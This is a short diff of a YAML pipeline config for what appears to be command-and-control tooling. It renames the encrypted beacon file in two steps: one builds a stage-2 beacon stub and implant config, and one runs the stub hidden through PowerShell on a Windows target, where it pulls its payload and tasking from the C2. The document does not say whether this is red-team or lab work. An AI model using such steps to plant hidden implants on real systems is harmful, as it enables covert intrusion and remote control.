@@ -108,7 +108,7 @@ steps:
   continue_on_error: true
 - id: beacon_build
   phase: c2
-  description: Build the stage-2 beacon stub (stub.exe, beacon.enc, implant config).
+  description: Build the stage-2 beacon stub (stub.exe, beacon_windows.enc, implant config).
   run: beacon
   timeout: 900
   continue_on_error: false
@@ -173,8 +173,8 @@ steps:
   timeout: 300
 - id: deliver_direct_run
   phase: c2
-  description: Run the stub detached; it pulls beacon.enc from /s/ and its tasking
-    config from the C2 itself.
+  description: Run the stub detached; it pulls beacon_windows.enc from /s/ and its
+    tasking config from the C2 itself.
   run: winbox exec --timeout 120 powershell -c Start-Process Z:\stub.exe -WindowStyle
     Hidden
   when: deliver == 'winbox' and mode == 'direct'
